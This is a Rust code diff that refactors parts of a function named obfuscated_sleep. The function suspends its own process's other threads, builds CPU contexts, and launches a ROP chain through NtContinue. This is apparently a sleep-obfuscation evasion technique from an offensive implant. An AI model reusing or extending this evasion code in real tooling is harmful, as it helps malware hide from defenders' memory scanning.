@@ -50,12 +50,11 @@ pub fn obfuscated_sleep(duration: Duration) {
 
             if Thread32First(h_snapshot, &mut te32).is_ok() {
                 loop {
-                    if te32.th32OwnerProcessID == current_pid && te32.th32ThreadID != current_tid {
-                        if let Ok(h_thread) = OpenThread(THREAD_SUSPEND_RESUME, false, te32.th32ThreadID) {
+                    if te32.th32OwnerProcessID == current_pid && te32.th32ThreadID != current_tid
+                        && let Ok(h_thread) = OpenThread(THREAD_SUSPEND_RESUME, false, te32.th32ThreadID) {
                             SuspendThread(h_thread);
                             suspended_threads.push(h_thread);
                         }
-                    }
                     if Thread32Next(h_snapshot, &mut te32).is_err() {
                         break;
                     }
@@ -158,7 +157,7 @@ pub fn obfuscated_sleep(duration: Duration) {
             }
             obf_vars.restored = true;
             
-            obf_vars.contexts[0] = original_context.clone();
+            obf_vars.contexts[0] = original_context;
             obf_vars.contexts[0].ContextFlags = windows::Win32::System::Diagnostics::Debug::CONTEXT_FLAGS(0x10000b);
 
             let base_rsp = obf_vars.contexts[0].Rsp;
@@ -178,7 +177,7 @@ pub fn obfuscated_sleep(duration: Duration) {
             obf_vars.contexts[0].Rdx = obf_vars.sleep_time_ms as u64;
 
             // Context 1: SetEvent
-            obf_vars.contexts[1] = obf_vars.contexts[0].clone();
+            obf_vars.contexts[1] = obf_vars.contexts[0];
             let mut safe_rsp = base_rsp - 0x200;
             safe_rsp &= !0xF;
             let caller_rsp = safe_rsp - 0x20;
@@ -190,7 +189,7 @@ pub fn obfuscated_sleep(duration: Duration) {
             obf_vars.contexts[1].Rcx = obf_vars.h_event.0 as u64;
 
             // Context 2: Cleanly restore original thread pool worker context
-            obf_vars.contexts[2] = original_context.clone();
+            obf_vars.contexts[2] = original_context;
             
             // Kick off the ROP chain!
             let nt_continue: unsafe extern "system" fn(*mut CONTEXT, BOOLEAN) = std::mem::transmute(obf_vars.nt_continue_addr);
